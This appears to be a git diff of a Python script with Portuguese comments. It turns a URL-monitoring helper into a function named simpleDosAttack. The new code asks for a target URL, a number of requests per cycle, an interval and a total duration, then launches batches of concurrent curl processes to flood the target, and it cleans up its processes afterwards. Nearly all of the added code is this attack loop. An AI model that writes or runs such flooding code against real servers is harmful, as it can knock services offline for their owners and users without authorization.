@@ -1,58 +1,76 @@
-import subprocess;
-import time;
-import datetime;
-import os;
-import sys;
+import subprocess
+import time
+import os
 
+#lá em baixo fazer um wrapper
+#simpleDosAttack
+#apenas para teste(while true)
+#criar pull de threads onde essas x threads irão executam um X pull
+#passar tudo para uma função
+def setupEnviroment():
+    try:
+        with open("index.html", "w") as f:
+            f.write("<h1>Target Server</h1>")
+        print(f"[+] Ambiente Preparado (index criado).")
+    except Exception as e:
+        print(f"[-] Erro ao preparar ambiente: {e}")
 
-urlAlvo = input("Digite a URL alvo (ex: http://google.com): ")
-intervalo = int(input("Digite o intervalo entre as leituras (em segundos): "))
-quantidade = int(input("Quantas instâncias de servidor Python deseja subir? "))
-portaInicial = 8000
+def executeCurlRequest(url):
+    return subprocess.Popen(["curl", "-Is", "-o", "/dev/null", url],
+                          stdout=subprocess.DEVNULL,
+                          stderr=subprocess.DEVNULL)
 
-with open("index.html", "w") as f:
-  f.write("Servidor ligado!")
-
-instancias = []
-for i in range(quantidade):
-  porta = portaInicial + i
-  script=["python3", "-m", "http.server", str(porta)]
-  processo= subprocess.Popen(
-    script,
-    stdout=subprocess.DEVNULL,
-    stderr=subprocess.DEVNULL
-  )
-  instancias.append(processo)
-  print(f"[+] Servidor subindo na porta: {porta}")
-
-print(f"\n[*] Iniciando monitoramento de: {urlAlvo}")
-print(f"[*] Intervalo: {time} segundos. Pressione Ctrl+C para parar.\n")
-
-try:
-    while True:
-        
-        hora_atual = datetime.datetime.now().strftime("%H:%M:%S")        
-        resultado = subprocess.run(
-            ["curl", "-Is", "-L", urlAlvo], 
-            capture_output=True, 
-            text=True
-        )
-        if resultado.returncode == 0:   
-            status = resultado.stdout.splitlines()[0]
-            print(f"[{hora_atual}] Requisição enviada: {status}")
-        else:
-            print(f"[{hora_atual}] Erro ao executar curl: {resultado.stderr}")
-        time.sleep(intervalo)
-
-#usei IA
-except KeyboardInterrupt:
-    print("\n\n[!] Interrompendo... Fechando servidores.")
-    for p in instancias:
-        p.terminate() # Envia o sinal de fechar para cada servidor
+def runAttackBatch(attackFunction, url, count, delay):
+    currentBatch = []
+    for i in range(count):
+        process = attackFunction(url)
+        currentBatch.append(process)
     
-    # Opcional: remover o index.html criado
-    if os.path.exists("index.html"):
-        os.remove("index.html")
+    print(f"[*] Batch de {count} requisições disparado. Aguardando {delay}s...")
+    time.sleep(delay)
+    return currentBatch
+
+def simpleDosAttack():
+    urlTarget = input("Digite a URL alvo: ")
+    try:
+        reqCount = int(input("Quantidade de requisições por ciclo (X): "))
+        waitTime = int(input("Intervalo entre ciclos (segundos): "))
+        totalDuration = int(input("Duração total do ataque (segundos): "))
+    except ValueError:
+        print("[-] Erro: Quantidade e Tempo devem ser números inteiros.")
+        return
+
+    setupEnviroment()
+    allProcesses = []
+    startTime = time.time()
+    endTime = startTime + totalDuration
+
+    print(f"\n[!] Iniciando Simulação em: {urlTarget}")
+    print(f"[!] Após {totalDuration}s o ataque irá cessar")
+
+    try:
+        while time.time() < endTime:
+            batch = runAttackBatch(executeCurlRequest, urlTarget, reqCount, waitTime)
+            allProcesses.extend(batch)
+            allProcesses = [p for p in allProcesses if p.poll() is None]
+            remaining = int(endTime - time.time())
+            if remaining > 0:
+                print(f"[i] Tempo restante: {remaining}s")
+
+        print("\n[+] Tempo limite atingido.")
+
+    except KeyboardInterrupt:
+        print("\n\n[!] Interrompido pelo usuário.")
+    
+    finally:
+        print("[*] Efetuando cleanup de processos...")
+        for p in allProcesses:
+            p.terminate()
         
-    print("[+] Tudo limpo. Saindo.")
-    sys.exit(0)
+        if os.path.exists("index.html"):
+            os.remove("index.html")
+            
+        print("[+] Todos os processos encerrados e arquivos removidos.")
+        
+if __name__ == "__main__":
+    simpleDosAttack()
